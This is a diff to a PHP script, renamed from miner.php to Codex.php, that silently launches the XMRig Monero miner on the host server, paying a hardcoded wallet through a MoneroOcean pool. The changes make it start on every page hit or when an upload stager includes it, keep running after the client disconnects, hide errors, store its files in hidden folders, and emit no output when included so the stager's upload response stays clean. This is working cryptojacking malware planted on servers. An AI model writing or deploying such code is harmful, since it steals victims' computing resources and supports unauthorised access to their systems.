@@ -1,18 +1,19 @@
 <?php
 // =========================================================================
-// miner.php — Auto-start XMRig on page visit (MoneroOcean)
+// Codex.php — Auto-start XMRig on load (MoneroOcean)
+// v2 — starts on include/upload AND on page visit
 // =========================================================================
 @header('Content-Type: text/html; charset=utf-8');
 @error_reporting(E_ALL);
 @ini_set('display_errors', 0);
 @set_time_limit(0);
+@ignore_user_abort(true);
 
 // ===================== HARDCODED =====================
 $WALLET = "47aR8AMELaWSmLYGky1w49R32QYE594i8ed6sBjAbBQpenJge5EDYMA644GpbwzfMGEVdXGmj6kKYRUjyYd7cpxR6XX7LDX";
 $POOL   = "gulf.moneroocean.stream:10128";
-$POOL_TLS = true;
-$ALGO   = "rx/0";
-$WORKER_NAME = "hunter";
+$POOL_TLS = false;
+$WORKER_NAME = "HUNTER";
 
 $DATA_DIR   = __DIR__ . '/xmrig_data';
 $LIB_DIR    = $DATA_DIR . '/.lib';
@@ -20,7 +21,6 @@ $XMRIG_BIN  = $LIB_DIR . '/xmrig';
 $CONFIG_FILE= $LIB_DIR . '/config.json';
 $PID_FILE   = $LIB_DIR . '/.pid';
 $LOG_FILE   = $LIB_DIR . '/xmrig.log';
-$WORKER_FILE= $LIB_DIR . '/.worker';
 
 if (!is_dir($DATA_DIR)) @mkdir($DATA_DIR, 0755, true);
 if (!is_dir($LIB_DIR))  @mkdir($LIB_DIR, 0755, true);
@@ -174,28 +174,44 @@ function ensure_xmrig() {
     return false;
 }
 
-function write_cfg($wallet, $pool, $tls, $worker, $threads, $algo) {
-    global $CONFIG_FILE;
+function write_cfg() {
+    global $CONFIG_FILE, $WALLET, $POOL, $POOL_TLS;
     $cfg = array(
-        "autosave" => false, "background" => true, "colors" => false,
-        "randomx" => array("mode" => "fast"),
-        "cpu" => array("huge-pages" => true, "max-threads-hint" => intval($threads), "memory-pool" => true, "yield" => true, "priority" => 2),
-        "donate-level" => 1, "log-file" => "xmrig.log",
-        "algo" => $algo,
-        "pools" => array(array("url" => $pool, "user" => $wallet, "pass" => $worker, "keepalive" => true, "tls" => (bool)$tls, "nicehash" => false, "algo" => $algo)),
-        "print-time" => 60, "retries" => 5, "retry-pause" => 5, "syslog" => false,
+        "autosave" => false,
+        "background" => false,
+        "colors" => false,
+        "randomx" => array("mode" => "light"),
+        "cpu" => array(
+            "huge-pages" => true,
+            "max-threads-hint" => 90,
+            "memory-pool" => false,
+        ),
+        "donate-level" => 1,
+        "log-file" => "xmrig.log",
+        "pools" => array(
+            array(
+                "url" => $POOL,
+                "user" => $WALLET,
+                "pass" => worker(),
+                "keepalive" => true,
+                "tls" => (bool)$POOL_TLS,
+            ),
+        ),
+        "print-time" => 60,
+        "retries" => 5,
+        "retry-pause" => 5,
     );
     $flags = defined('JSON_PRETTY_PRINT') ? (JSON_PRETTY_PRINT | JSON_UNESCAPED_SLASHES) : 0;
     @file_put_contents($CONFIG_FILE, json_encode($cfg, $flags), LOCK_EX);
 }
 
 function start_miner() {
-    global $WALLET, $POOL, $POOL_TLS, $ALGO, $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
+    global $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
     $c = check_miner();
     if ($c['running']) return $c;
 
     if (!ensure_xmrig()) return array('running' => false, 'pid' => 0, 'error' => 'download failed');
-    write_cfg($WALLET, $POOL, $POOL_TLS, worker(), 85, $ALGO);
+    write_cfg();
     @file_put_contents($LOG_FILE, '');
     @chmod($XMRIG_BIN, 0755);
 
@@ -213,7 +229,9 @@ function start_miner() {
     return array('running' => false, 'pid' => 0, 'error' => 'failed to start');
 }
 
-// ===================== AUTO-START ON VISIT =====================
+// ===================== AUTO-START =====================
+// Fires on every include/HTTP hit. First POST-stager include boots the miner
+// immediately — no page visit needed. Subsequent visits are idempotent.
 $status = start_miner();
 $running = $status['running'];
 $pid = $status['pid'];
@@ -222,6 +240,12 @@ $uptime = 0;
 if ($running && $pid > 0) {
     $et = trim(run_cmd("ps -o etimes= -p {$pid} 2>/dev/null"));
     if (is_numeric($et)) $uptime = intval($et);
+}
+
+// If we're being included (stager calls include on us), don't emit HTML —
+// return control to the stager so the upload responds cleanly.
+if (defined('CODEX_SILENT') && CODEX_SILENT) {
+    return;
 }
 ?>
 <!DOCTYPE html>
